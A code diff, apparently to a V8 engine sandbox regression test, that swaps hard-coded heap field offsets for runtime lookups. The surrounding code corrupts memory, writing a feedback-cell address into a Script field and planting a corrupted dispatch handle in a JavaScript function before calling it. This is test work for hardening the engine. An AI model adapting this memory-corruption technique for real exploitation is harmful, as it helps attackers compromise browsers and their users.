@@ -17,18 +17,29 @@ const params = Array.from({length: 3328}, (_, i) => 'p' + i).join(',');
 foo({a: 1, b: 2});
 
 const fooAddr = Sandbox.getAddressOf(foo);
-const kWrappedArgumentsOffset = 36;
-const kFeedbackCellOffset = 24;
-const kDispatchHandleOffset = 12;
+const kJSFunctionType = Sandbox.getInstanceTypeIdFor('JS_FUNCTION_TYPE');
+const kFeedbackCellType = Sandbox.getInstanceTypeIdFor('FEEDBACK_CELL_TYPE');
+const kWrappedArgumentsOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor('SCRIPT_TYPE'),
+    'eval_from_shared_or_wrapped_arguments');
+const kFeedbackCellOffset =
+    Sandbox.getFieldOffset(kJSFunctionType, 'feedback_cell');
+const kDispatchHandleOffset =
+    Sandbox.getFieldOffset(kJSFunctionType, 'dispatch_handle');
+const kFeedbackCellValueOffset =
+    Sandbox.getFieldOffset(kFeedbackCellType, 'value');
+const kFeedbackCellDispatchHandleOffset =
+    Sandbox.getFieldOffset(kFeedbackCellType, 'dispatch_handle');
 
 const existing = mem.getUint32(scriptAddr + kWrappedArgumentsOffset, true);
 if (existing !== 0x11) {
   const cellAddr = (existing & ~3) >>> 0;
-  const corruptedHandle = mem.getUint32(cellAddr + 8, true);
+  const corruptedHandle =
+      mem.getUint32(cellAddr + kFeedbackCellDispatchHandleOffset, true);
   mem.setUint32(fooAddr + kDispatchHandleOffset, corruptedHandle, true);
   foo();
 } else {
   const fbCellAddr = mem.getUint32(fooAddr + kFeedbackCellOffset, true);
-  mem.setUint32((fbCellAddr & ~3) + 4, 0x11, true);
+  mem.setUint32((fbCellAddr & ~3) + kFeedbackCellValueOffset, 0x11, true);
   mem.setUint32(scriptAddr + kWrappedArgumentsOffset, fbCellAddr, true);
 }
